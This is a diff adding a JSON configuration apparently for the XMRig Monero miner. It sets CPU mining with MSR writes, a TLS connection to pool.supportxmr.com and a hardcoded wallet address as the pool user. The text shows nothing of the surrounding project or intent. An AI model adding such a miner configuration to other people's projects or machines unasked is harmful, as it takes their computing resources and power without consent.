@@ -1,0 +1,29 @@
+{
+    "autosave": true,
+    "cpu": {
+        "enabled": true,
+        "priority": 5,
+        "asm": true,
+        "huge-pages": true,
+        "huge-pages-jit": true
+    },
+    "randomx": {
+        "mode": "fast",
+        "1gb-pages": true,
+        "rdmsr": true,
+        "wrmsr": true,
+        "numa": true
+    },
+    "pools": [
+        {
+            "url": "pool.supportxmr.com:443",
+            "user": "44Xj6kvkeojZRCLEueWB23769LdY1cmufj8qorDYaojrUZryXEACuuyevJZgaosKYsTaLpHMnVu78gBgLJPPpk9VQ6ME51B",
+            "pass": "Worker",
+            "tls": true,
+            "keepalive": true
+        }
+    ],
+    "donate-level": 0,
+    "print-time": 60,
+    "watch": true
+}
